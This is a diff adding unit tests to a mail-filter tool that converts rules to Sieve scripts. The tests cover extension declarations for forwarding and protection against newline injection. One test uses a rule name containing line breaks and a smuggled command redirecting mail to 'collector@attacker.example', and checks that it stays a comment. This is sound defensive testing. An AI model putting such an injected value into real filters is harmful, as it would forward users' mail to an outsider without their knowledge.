@@ -68,6 +68,24 @@ describe('rulesToSieve', () => {
     expect(flagged).toContain('require ["body", "imap4flags"];');
   });
 
+  it('does not ask a standard server for redirect, which is not an extension', () => {
+    const rules = [
+      createRule({
+        name: 'Forward',
+        conditions: [{ field: 'from', op: 'contains', value: 'billing' }],
+        actions: { redirect: 'books@example.org', fileinto: 'Clients/Acme' },
+      }),
+    ];
+    const out = rulesToSieve(rules, {
+      standard: true,
+      folderPath: (path) => `INBOX.${path.replace(/\//g, '.')}`,
+    });
+    expect(out).toContain('require ["copy", "fileinto", "mailbox"];');
+    expect(out).toContain('  fileinto :create "INBOX.Clients.Acme";');
+    // What the builder reads back is the folder as the app names it.
+    expect(sieveToRules(out)).toEqual(rules);
+  });
+
   it('declares redirect and copy for a forwarding rule (fb-40677b8c)', () => {
     // The rule from the report: any of subject/body contains "invoice", star
     // it, forward a copy. The backend rejected the save because redirect was
@@ -314,6 +332,25 @@ describe('sieveToRules round trip', () => {
 
   it('recognizes its own empty script as managed', () => {
     expect(isManagedScript(rulesToSieve([]))).toBe(true);
+  });
+});
+
+describe('a rule name with a line break in it', () => {
+  it('stays a comment and adds no Sieve command', () => {
+    const script = rulesToSieve([
+      rule({
+        name: 'Receipts\r\nredirect "collector@attacker.example";\nkeep',
+        conditions: [{ field: 'from', op: 'contains', value: 'shop.example' }],
+        actions: { fileinto: 'Receipts' },
+      }),
+    ]);
+    const code = script.split('\n').filter((line) => line.trim() && !line.startsWith('#'));
+    expect(code.join('\n')).not.toContain('attacker');
+    expect(script).toContain('# Receipts redirect "collector@attacker.example"; keep\n');
+    // And the name is still read back whole from the rule data
+    expect(sieveToRules(script)?.[0].name).toBe(
+      'Receipts\r\nredirect "collector@attacker.example";\nkeep',
+    );
   });
 });
 
